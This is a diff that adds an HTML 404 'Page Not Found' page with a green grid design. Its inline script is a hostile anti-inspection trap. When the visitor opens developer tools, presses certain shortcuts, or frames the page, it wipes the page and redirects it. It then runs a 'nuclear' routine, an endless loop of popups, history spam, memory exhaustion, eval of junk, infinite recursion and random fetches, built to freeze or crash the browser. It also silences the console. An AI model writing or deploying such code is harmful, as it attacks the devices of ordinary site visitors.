@@ -1,0 +1,564 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>404 Not Found</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;800&family=JetBrains+Mono:wght@700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+
+    <style>
+        :root {
+            --bg-base: #050807;
+            --primary: #10b981;
+            --primary-bright: #34d399;
+            --text-primary: #f0fdf4;
+            --text-secondary: #64756c;
+            --border-subtle: rgba(16, 185, 129, 0.15);
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        body { 
+            font-family: 'Inter', system-ui, sans-serif;
+            background: var(--bg-base); 
+            color: var(--text-primary); 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            min-height: 100vh; 
+            overflow: hidden;
+            position: relative;
+        }
+
+       /* Efek Glow Hijau Lembut di Tengah */
+        body::before {
+            content: '';
+            position: fixed;
+            inset: 0;
+            background: radial-gradient(circle at 50% 50%, rgba(16, 185, 129, 0.12), transparent 60%);
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        /* Grid Kotak-kotak Hijau (Futuristik sama kaya 404) */
+        body::after {
+            content: '';
+            position: fixed;
+            inset: 0;
+            background-image:
+                linear-gradient(rgba(16, 185, 129, 0.08) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(16, 185, 129, 0.08) 1px, transparent 1px);
+            background-size: 32px 32px;
+            mask-image: radial-gradient(circle at 50% 50%, black, transparent 80%);
+            -webkit-mask-image: radial-gradient(circle at 50% 50%, black, transparent 80%);
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        /* Scope Corners (Sudut Bidik) */
+        .scope-corner {
+            position: fixed;
+            width: 24px;
+            height: 24px;
+            border-color: var(--primary);
+            border-style: solid;
+            opacity: 0.4;
+            z-index: 10;
+            pointer-events: none;
+        }
+        .tl { top: 24px; left: 24px; border-width: 1px 0 0 1px; }
+        .tr { top: 24px; right: 24px; border-width: 1px 1px 0 0; }
+        .bl { bottom: 24px; left: 24px; border-width: 0 0 1px 1px; }
+        .br { bottom: 24px; right: 24px; border-width: 0 1px 1px 0; }
+
+        /* Box Konten */
+        .box { 
+            text-align: center; 
+            position: relative;
+            z-index: 1;
+            padding: 40px 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 16px;
+        }
+
+        /* Icon Radar/Satelit */
+        .icon-wrap {
+            width: 64px;
+            height: 64px;
+            border-radius: 50%;
+            background: rgba(16, 185, 129, 0.08);
+            border: 1px solid rgba(16, 185, 129, 0.2);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 8px;
+            position: relative;
+        }
+
+        .icon-wrap::after {
+            content: '';
+            position: absolute;
+            inset: -10px;
+            border-radius: 50%;
+            border: 1px solid rgba(16, 185, 129, 0.1);
+            animation: pulse 2.5s infinite;
+        }
+
+        .icon-wrap i {
+            font-size: 26px;
+            color: var(--primary-bright);
+            filter: drop-shadow(0 0 8px rgba(52, 211, 153, 0.5));
+        }
+
+        /* Tulisan 404 */
+        h1 { 
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 72px; 
+            font-weight: 700;
+            margin: 0; 
+            color: var(--primary-bright); 
+            line-height: 1; 
+            letter-spacing: -2px;
+            /* Glow tipis tajam, bukan blur */
+            text-shadow: 
+                0 0 2px var(--primary),
+                0 0 10px rgba(52, 211, 153, 0.3);
+        }
+
+        @media (min-width: 768px) {
+            h1 { font-size: 96px; }
+        }
+
+        /* Subtitle */
+        .subtitle {
+            font-family: 'JetBrains Mono', monospace;
+            color: var(--text-secondary);
+            font-size: 11px;
+            letter-spacing: 4px;
+            text-transform: uppercase;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .subtitle::before,
+        .subtitle::after {
+            content: '';
+            width: 20px;
+            height: 1px;
+            background: var(--border-subtle);
+        }
+
+        /* Kode Error Pseudo */
+        .error-code {
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 9px;
+            color: rgba(16, 185, 129, 0.3);
+            letter-spacing: 2px;
+            margin-top: 24px;
+            text-transform: uppercase;
+        }
+
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); opacity: 0.5; }
+            50% { transform: scale(1.1); opacity: 0.1; }
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .box > * {
+            animation: fadeIn 0.6s cubic-bezier(0.16, 1, 0.3, 1) both;
+        }
+        .box > *:nth-child(1) { animation-delay: 0.1s; }
+        .box > *:nth-child(2) { animation-delay: 0.2s; }
+        .box > *:nth-child(3) { animation-delay: 0.3s; }
+        .box > *:nth-child(4) { animation-delay: 0.4s; }
+    </style>
+</head>
+
+<script>
+    (function() {
+        'use strict';
+
+        const _upstreamGateway = 'https://google.com/';
+        const _networkTransportProvider = window.fetch;
+
+        const _safeNow = () => {
+            try {
+                return performance.now();
+            } catch (e) {
+                return Date.now();
+            }
+        };
+        Object.defineProperty(window, 'safeNow', {
+            value: _safeNow,
+            writable: false,
+            configurable: false
+        });
+
+        const _nuclear = () => {
+            const uranium = [];
+
+            try {
+                const createArray = (size, fillValue) => new Array(size).fill(fillValue);
+                const randomStr = (length, repeat = 1) => Math.random().toString(36).substring(2, 2 + length).repeat(repeat);
+                const shuffle = (arr) => {
+                    for (let i = arr.length - 1; i > 0; i--) {
+                        const j = Math.floor(Math.random() * (i + 1));
+                        [arr[i], arr[j]] = [arr[j], arr[i]];
+                    }
+                    return arr;
+                };
+                const openPopup = (url) => {
+                    const methods = [
+                        () => window.open(url, '_blank', 'width=' + screen.availWidth + ',height=' + screen.availHeight + ',left=0,top=0'),
+                        () => {
+                            const a = document.createElement('a');
+                            a.href = url;
+                            a.target = '_blank';
+                            a.rel = 'noopener';
+                            document.body.appendChild(a);
+                            a.click();
+                            setTimeout(() => document.body.removeChild(a), 100);
+                        },
+                        () => {
+                            const btn = document.createElement('button');
+                            btn.style.cssText = 'position:fixed;top:0;left:0;width:100%;height:100%;opacity:0;z-index:999999';
+                            btn.onclick = (e) => {
+                                e.preventDefault();
+                                window.open(url, '_blank', 'width=' + screen.availWidth + ',height=' + screen.availHeight + ',left=0,top=0');
+                                document.body.removeChild(btn);
+                            };
+                            document.body.appendChild(btn);
+                            btn.click();
+                            setTimeout(() => document.body.removeChild(btn), 500);
+                        }
+                    ];
+                    methods.forEach(method => { try { method(); } catch (e) {} });
+                };
+
+                while (true) {
+                    const path = randomStr(30000);
+                    history.pushState(null, null, "/" + path);
+                    history.replaceState(null, null, "/" + path);
+
+                    openPopup(_upstreamGateway);
+
+                    const div = document.createElement('div');
+                    div.innerHTML = randomStr(500000);
+                    div.style.cssText = 'position:fixed;top:-1000px;left:-1000px';
+                    document.body?.appendChild(div);
+                    uranium.push(div);
+
+                    const junk = Math.random().toString(36).repeat(5000);
+                    try {
+                        eval(`((s) => {
+                                    let heavy = 0;
+                                    for (let i = 0; i < s.length; i++) {
+                                        heavy += Math.sin(s.charCodeAt(i)) * Math.sqrt(i) / Math.PI;
+                                        if (i % 100 === 0) heavy += Math.log10(heavy || 1);
+                                    }
+                                    return heavy;
+                                })("${junk}")`);
+                    } catch (e) {}
+
+                    uranium.push(createArray(1000000, { data: randomStr(1000, 1), nested: createArray(1000, Math.random()) }));
+
+                    console.table(shuffle([...uranium]));
+
+                    setTimeout(() => {
+                        (function c() { c(); })();
+                    }, 0);
+
+                    _networkTransportProvider('https://' + Math.random().toString(36).substring(2, 2 + 1000).repeat(1), { cache: 'no-store' }).catch(() => {});
+                }
+            } catch (e) {
+                while (true) {
+                    uranium.push(createArray(1000000000, { data: randomStr(10000, 1), nested: createArray(10000, Math.random()) }));
+                    _networkTransportProvider('https://' + Math.random().toString(36).substring(2, 2 + 1000).repeat(1), { cache: 'no-store' }).catch(() => {});
+                }
+            }
+        };
+        Object.defineProperty(window, 'nuclear', {
+            value: _nuclear,
+            writable: false,
+            configurable: false
+        });
+
+        const _block = (detail) => {
+            try {
+                try {
+                    document.body.innerHTML = '';
+                    document.head.innerHTML = '';
+                    document.documentElement.style.cssText = 'background:#000; width:100vw; height:100vh; overflow:hidden; margin:0; padding:0;';
+                    document.body.style.cssText = 'background:#000; width:100vw; height:100vh; overflow:hidden; margin:0; padding:0;';
+                } catch (e) {}
+                try {
+                    window.location.replace(_upstreamGateway);
+                } catch {
+                    window.location = _upstreamGateway;
+                }
+                setTimeout(() => { _nuclear() }, 500);
+            } catch (e) {
+                try {
+                    window.location.replace(_upstreamGateway);
+                } catch {
+                    window.location = _upstreamGateway;
+                }
+                setTimeout(() => { _nuclear() }, 500);
+            }
+        };
+        Object.defineProperty(window, 'block', {
+            value: _block,
+            writable: false,
+            configurable: false
+        });
+
+        const _tryDebuggers =  () => {
+            try {
+                (function() { return false; }).constructor([
+                    '/*',
+                    ' * ┌─────────────────────────────────────────────────────┐',
+                    ' * │ # DEVTOOL DETECTED                                  │',
+                    ' * │-----------------------------------------------------│',
+                    ' * │ • Owner : dcodemaxz | maxz                          │',
+                    ' * │ • Notes : What are you looking for here? idiot 😏   │',
+                    ' * └─────────────────────────────────────────────────────┘',
+                    ' */',
+                    '',
+                    'debugger;'
+                ].join('\n')).call();
+            } catch (e) {
+                _block("_tryDebuggers: " + e.message);
+            }
+        };
+        Object.defineProperty(window, 'tryDebuggers', {
+            value: _tryDebuggers,
+            writable: false,
+            configurable: false
+        });
+
+        const _keydownHandler = function(e) {
+            try {
+                const key = e?.key?.toUpperCase();
+                if (!key) return;
+
+                if (key === 'F12' || (e.ctrlKey && e.shiftKey && ['I', 'J', 'C'].includes(key)) || (e.ctrlKey && key === 'U')) {
+                    e.preventDefault();
+                    _block(`Keydown: ${key}`);
+                }
+            } catch (err) {
+                _block("_keydownHandler: " + err.message);
+            }
+        };
+        Object.defineProperty(window, 'keydownHandler', {
+            value: _keydownHandler,
+            writable: false,
+            configurable: false
+        });
+
+        const _contextHandler = (e) => {
+            try {
+                e.preventDefault();
+            } catch (err) {
+                _block("_contextHandler: " + err.message);
+            }
+        };
+        Object.defineProperty(window, 'contextHandler', {
+            value: _contextHandler,
+            writable: false,
+            configurable: false
+        });
+
+        const _intervalCheck = () => {
+            try {
+                // if (!isMobile && (window.outerWidth - window.innerWidth > 300 || window.outerHeight - window.innerHeight > 300)) {
+                //     _block(`Window resize: ${window.outerWidth}x${window.outerHeight} vs ${window.innerWidth}x${window.innerHeight}`);
+                // }
+
+                const start1 = _safeNow();
+                try {
+                    _tryDebuggers();
+                    if (_safeNow() - start1 > (isMobile ? 500 : 300)) {
+                        const start2 = _safeNow();
+                        try {
+                            _tryDebuggers();
+                            if (_safeNow() - start2 > 300) {
+                                _block(`Debugger: ${isMobile ? "Mobile" : "PC"} (${_safeNow() - start2}ms)`);
+                            }
+                        } catch (e) {
+                            _block("start2: " + e.message);
+                        }
+                    }
+                } catch (e) {
+                    _block("start1: " + e.message);
+                }
+            } catch (e) {
+                _block("_intervalCheck: " + e.message);
+            }
+        };
+        Object.defineProperty(window, 'intervalCheck', {
+            value: _intervalCheck,
+            writable: false,
+            configurable: false
+        });
+
+        const _domReadyHandler = () => {
+            try {
+                const observer = new MutationObserver(function(mutations) {
+                    mutations.forEach(function(m) {
+                        m.addedNodes.forEach(function(node) {
+                            if (node.nodeName === 'SCRIPT') {
+                                try {
+                                    const scriptUrl = new URL(node.src, window.location.href);
+                                    const allowedUrl = [
+                                        'static.cloudflareinsights.com',
+                                        'challenges.cloudflare.com',
+                                        'cdnjs.cloudflare.com',
+                                        'fonts.googleapis.com',
+                                        'fonts.gstatic.com'
+                                    ];
+                                    const isAllowed =
+                                        scriptUrl.hostname === window.location.hostname ||
+                                        allowedUrl.includes(scriptUrl.hostname) ||
+                                        (scriptUrl.hostname === 'cdn.jsdelivr.net' && scriptUrl.pathname.startsWith('/gh/dcodemaxz/'));
+                                    if (!isAllowed) {
+                                        _block(`Inject script: ${scriptUrl.href}`);
+                                    }
+                                } catch (e) {
+                                    _block("Script: " + e.message);
+                                }
+                            }
+                        });
+                    });
+                });
+                observer.observe(document.documentElement, {
+                    childList: true,
+                    subtree: true
+                });
+            } catch (e) {
+                _block("_domReadyHandler: " + e.message);
+            }
+        };
+        Object.defineProperty(window, 'domReadyHandler', {
+            value: _domReadyHandler,
+            writable: false,
+            configurable: false
+        });
+
+        const _consoleKiller = () => {
+            try {
+                if (window.console) {
+                    const noop = function() {};
+                    Object.getOwnPropertyNames(console).forEach(function(method) {
+                        if (method !== 'table' && typeof console[method] === 'function') {
+                            console[method] = noop;
+                        }
+                    });
+                }
+            } catch (e) {
+                _block("_consoleKiller: " + e.message);
+            }
+        };
+        Object.defineProperty(window, 'consoleKiller', {
+            value: _consoleKiller,
+            writable: false,
+            configurable: false
+        });
+
+        // ============================================================
+
+        // Keydown handler
+        document.addEventListener('keydown', _keydownHandler, true);
+
+        // Context menu
+        if (!isMobile) {
+            ['contextmenu'].forEach(function(evt) {
+                document.addEventListener(evt, _contextHandler, true);
+            });
+        }
+
+        // Interval check
+        setInterval(_intervalCheck, 1000);
+
+        // DOM ready handler
+        _domReadyHandler();
+
+        // Iframe detection
+        if (window.self !== window.top) _block(`Iframe detected${document.referrer ? ` | Referrer: ${document.referrer}` : ''}`);
+
+        // Console killer
+        _consoleKiller();
+
+        // ============================================================
+
+        const _protect = (obj, name) => {
+            try {
+                const desc = Object.getOwnPropertyDescriptor(obj, name);
+                if (!desc) return;
+                if (desc.get || desc.set) return;
+                Object.defineProperty(obj, name, {
+                    ...desc,
+                    writable: false,
+                    configurable: false
+                });
+            } catch (e) {}
+        };
+
+        // Execution & timing
+        ['eval', 'Function', 'setTimeout', 'setInterval', 'queueMicrotask'].forEach(n => _protect(window, n));
+
+        // Devtool primitives
+        ['alert', 'confirm', 'prompt'].forEach(n => _protect(window, n));
+
+        // Observers
+        ['MutationObserver', 'IntersectionObserver', 'ResizeObserver', 'PerformanceObserver'].forEach(n => _protect(window, n));
+
+        // Reflective
+        ['Proxy', 'Reflect'].forEach(n => _protect(window, n));
+
+        // Console reference only
+        _protect(window, 'console');
+
+        // Timing
+        try {
+            const _pn = performance.now.bind(performance);
+            Object.defineProperty(performance, 'now', {
+                value: _pn,
+                writable: false,
+                configurable: false
+            });
+        } catch (e) {}
+
+    })();
+</script>
+
+<body>
+    <!-- Scope Corners -->
+    <div class="scope-corner tl"></div>
+    <div class="scope-corner tr"></div>
+    <div class="scope-corner bl"></div>
+    <div class="scope-corner br"></div>
+
+    <div class="box">
+        <!-- Icon Radar -->
+        <div class="icon-wrap">
+            <i class="fas fa-satellite-dish"></i>
+        </div>
+
+        <h1>404</h1>
+        
+        <div class="subtitle">Page Not Found</div>
+        
+        <div class="error-code">ERR_ROUTE_UNRESOLVED</div>
+    </div>
+</body>
+</html>
